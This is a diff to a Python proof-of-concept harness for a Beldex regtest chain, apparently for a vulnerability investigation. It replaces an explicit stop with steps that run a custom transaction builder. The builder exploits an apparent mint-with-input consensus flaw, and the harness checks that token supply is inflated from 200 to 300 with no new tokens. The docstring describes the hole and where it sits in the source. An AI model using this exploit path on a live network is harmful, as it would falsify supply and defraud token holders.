@@ -12,21 +12,18 @@ What this does, entirely on a throwaway private chain in the CI runner:
   3. Registers a token (initial supply 100, max 1000, 0 decimals), mines a
      confirmation, reads get_token_info + wallet token balance.
   4. Control: a normal stock mint_token of 100. Supply and spendable
-     balance must both rise by 100.
-  5. Stops with an explicit BLOCKER (exit 2): the stock wallet cannot form
-     the vulnerable mint-with-ZY-input transaction. In
-     src/wallet/wallet2.cpp create_transactions_2(), a mint_token tx sets
-     no token_needed_money ("minted token outputs do not require wallet
-     token inputs", line 13164 at 51bdf70), skips the token balance check
-     (line 13256), skips preferred token input selection (lines
-     13424-13425), and preloads destinations with adding_fee=true
-     (line 13397), so only native BDX inputs are ever selected. Neither
-     the CLI `mint_token <token_id> <amount>` nor the wallet RPC
-     `mint_token` exposes a way to add a ZY input.
-     This harness deliberately does NOT patch wallet/consensus code to
-     force it. Level 1 (unit test) already proves the consensus hole;
-     a full Level-2 proof needs a custom tx builder using the tree's
-     crypto libraries, which is a separate decision.
+     balance must both rise by 100 (100 -> 200).
+  5. Vulnerable step: the custom builder (beldex-poc-mint-with-input,
+     poc-l2/mint_with_input_builder.cpp) builds a mint_token tx that also
+     spends one ZY input of exactly 100, declares 100, and outputs 60+40.
+     The stock wallet cannot form this tx (wallet2.cpp create_transactions_2
+     never selects token inputs for a mint); the builder reuses the tree's
+     own construct_tx, whose 51bdf70 balance proof does not join the
+     declared emission commitment into the equation for mint. Expected:
+     current_supply/total_minted rise 200 -> 300 while the wallet token
+     balance stays 200 -- supply accounting inflated, zero new tokens.
+  Any failed assertion or builder error exits non-zero with an explicit
+  message; a green run means the Level-2 proof held end-to-end.
 
 No mainnet, no public testnet, no real BDX, no user wallet/seed.
 """
@@ -43,6 +40,7 @@ WALLET_RPC = "http://127.0.0.1:18082"
 WORK = os.environ.get("POC_WORK", "/tmp/beldex-poc-l2")
 BELDEXD = os.environ["BELDEXD"]
 WALLET = os.environ["BELDEX_WALLET_RPC"]
+BUILDER = os.environ["POC_BUILDER"]
 
 
 def rpc(base, method, params=None, timeout=30):
@@ -105,6 +103,29 @@ def token_balance(token_id):
     return None
 
 
+def start_wallet():
+    proc = subprocess.Popen([
+        WALLET, "--regtest", "--disable-rpc-login",
+        "--wallet-dir", WORK + "/wallets",
+        "--rpc-bind-ip", "127.0.0.1", "--rpc-bind-port", "18082",
+        "--daemon-address", DAEMON_RPC, "--trusted-daemon",
+        "--log-file", WORK + "/wallet.log",
+    ], stdout=open(WORK + "/wallet.stdout", "ab"),
+       stderr=subprocess.STDOUT)
+    wait_rpc(WALLET_RPC, "get_version", proc, "wallet-rpc")
+    return proc
+
+
+def stop_wallet(proc):
+    if proc and proc.poll() is None:
+        proc.terminate()
+        try:
+            proc.wait(timeout=15)
+        except subprocess.TimeoutExpired:
+            proc.kill()
+            proc.wait(timeout=15)
+
+
 def main():
     os.makedirs(WORK + "/daemon", exist_ok=True)
     os.makedirs(WORK + "/wallets", exist_ok=True)
@@ -132,15 +153,7 @@ def main():
         info = wait_rpc(DAEMON_RPC, "get_info", daemon, "beldexd")
         print("daemon info:", json.dumps(info)[:300], flush=True)
 
-        wallet = subprocess.Popen([
-            WALLET, "--regtest", "--disable-rpc-login",
-            "--wallet-dir", WORK + "/wallets",
-            "--rpc-bind-ip", "127.0.0.1", "--rpc-bind-port", "18082",
-            "--daemon-address", DAEMON_RPC, "--trusted-daemon",
-            "--log-file", WORK + "/wallet.log",
-        ], stdout=open(WORK + "/wallet.stdout", "wb"),
-           stderr=subprocess.STDOUT)
-        wait_rpc(WALLET_RPC, "get_version", wallet, "wallet-rpc")
+        wallet = start_wallet()
         rpc(WALLET_RPC, "create_wallet",
             {"filename": "poc", "password": "", "language": "English"})
         address = rpc(WALLET_RPC, "get_address",
@@ -192,14 +205,62 @@ def main():
               flush=True)
         assert after["current_supply"] == 200, after
         assert after.get("total_minted", 200) == 200, after
+        bal_before = token_balance(token_id)
+        print("wallet token balance after control mint:",
+              json.dumps(bal_before), flush=True)
+        assert bal_before and bal_before["balance"] == 200, bal_before
         print("CONTROL OK: normal mint raised supply 100 -> 200 with real "
               "new outputs.", flush=True)
 
-        print("BLOCKER: stock wallet cannot form mint-with-ZY-input tx "
-              "(wallet2.cpp:13164,13256,13397,13424-13425 at 51bdf70). "
-              "Vulnerable step not attempted; see poc-l2/README.md.",
+        # Age the token outputs so the ZY ring has enough mature decoys
+        # (only 11 ZY outputs exist on this chain: 10 register + 1 mint).
+        mine(30, address)
+        before = rpc(DAEMON_RPC, "get_token_info", {"token_id": token_id})
+        bal_before = token_balance(token_id)
+        print("POC_L2_BEFORE supply:", json.dumps(before), flush=True)
+        print("POC_L2_BEFORE wallet token balance:",
+              json.dumps(bal_before), flush=True)
+        assert before["current_supply"] == 200, before
+        assert before.get("total_minted", 200) == 200, before
+        assert bal_before and bal_before["balance"] == 200, bal_before
+
+        # Vulnerable step: custom builder spends a 100 ZY input inside a
+        # mint declaring 100, outputs 60+40. The builder opens the wallet
+        # file itself, so wallet-rpc must release it first.
+        stop_wallet(wallet)
+        wallet = None
+        builder = subprocess.run(
+            [BUILDER, "--wallet", WORK + "/wallets/poc",
+             "--daemon", DAEMON_RPC, "--token-id", token_id,
+             "--amount", "100"],
+            capture_output=True, text=True, timeout=600)
+        print("builder stdout:", builder.stdout, flush=True)
+        print("builder stderr:", builder.stderr, flush=True)
+        if builder.returncode != 0 or "POC_TX_RELAYED=" not in builder.stdout:
+            raise RuntimeError(
+                f"custom builder failed rc={builder.returncode}; "
+                "Level 2 NOT proven")
+
+        wallet = start_wallet()
+        rpc(WALLET_RPC, "open_wallet",
+            {"filename": "poc", "password": ""})
+        mine(5, address)
+
+        after = rpc(DAEMON_RPC, "get_token_info", {"token_id": token_id})
+        bal_after = token_balance(token_id)
+        print("POC_L2_AFTER supply:", json.dumps(after), flush=True)
+        print("POC_L2_AFTER wallet token balance:",
+              json.dumps(bal_after), flush=True)
+        assert after["current_supply"] == 300, (
+            f"expected supply 300 after vulnerable mint, got {after}")
+        assert after.get("total_minted", 300) == 300, after
+        assert bal_after and bal_after["balance"] == 200, (
+            f"expected wallet token balance still 200, got {bal_after}")
+        print("POC_L2_PROVEN: mint-with-input raised current_supply/"
+              "total_minted 200 -> 300 while wallet token balance stayed "
+              "200. Supply accounting inflated with zero new tokens.",
               flush=True)
-        return 2
+        return 0
     finally:
         for proc in (wallet, daemon):
             if proc and proc.poll() is None:
